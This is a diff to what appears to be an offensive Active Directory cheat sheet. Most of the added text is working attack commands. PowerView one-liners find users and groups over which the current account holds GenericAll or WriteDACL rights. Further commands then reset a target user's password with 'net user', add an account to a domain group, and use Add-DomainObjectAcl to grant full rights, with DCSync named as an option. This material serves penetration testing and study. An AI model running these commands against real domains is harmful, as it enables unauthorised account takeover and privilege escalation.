@@ -473,6 +473,11 @@ Get-ObjectAcl -SamAccountName <username> -ResolveGUIDs
 Get-ObjectAcl -ADSprefix 'CN=Administrator,CN=Users' -Verbose
 Get-ObjectAcl -ADSpath "LDAP://CN=Domain Admins,CN=Users,DC=corp,DC=local" -ResolveGUIDS -Verbose
 Get-PathAcl -Path "\\dc01.corp.local\sysvol"
+Get-ObjectAcl -Identity <username>
+
+# Add a field with the resolotuion of the SID
+Get-ObjectAcl -Identity <username> -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_}
+
 ```
 
 * ADModule:
@@ -486,6 +491,56 @@ PowerView has a module named `ACLScanner` that finds interesting ACL such as ACL
 ```powershell
 Invoke-ACLScanner -ResolveGUIDs
 Invoke-ACLScanner -ResolveGUIDs | ?{$_.IdentityReferenceName -match "RDPUsers"}
+```
+
+### Abusing GenericAll
+
+`GenericAll` access right gives us full control of the targeted object.
+
+#### Over a User
+
+Let's enumerate all domain users that our current account has a `GenericAll` rights to.
+
+```powershell
+Get-DomainUser | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
+```
+
+> **Note**: With the previous command we are checking if our user has the ACL. Remember to do the same with the groups we are member of.
+
+With `GenericAll` over a user we can change his password.
+
+```
+net user targetuser P4ssw0rd /domain
+```
+
+#### Over a Group
+
+Let's enumerate all groups that our current accoutn has a `GenericAll`.
+
+```powershell
+Get-DomainGroup | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
+```
+
+> **Note**: With the previous command we are checking if our user has the ACL. Remember to do the same with the groups we are member of.
+
+We can add a user to the domain group.
+
+```
+net group TargetGroup benjugat /domain /add
+```
+
+### Abusing WriteDACL
+
+`WriteDACL` grants permission to modify the DACL itself.
+
+```
+Get-DomainUser | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Foreach-Object {if ($_.Identity -eq $("$env:UserDomain\$env:Username")) {$_}}
+```
+
+We can use `Add-DomainObjectAcl` to apply additional access rights such as `GenericAll`, `GenericWrite` or `DCSync` if it's the domain object.
+
+```powershell
+Add-DomainObjectAcl -TargetIdentity <targetusername> -PrincipalIdentity <our_user> -Rights All
 ```
 
 ## Domain Trust Mapping
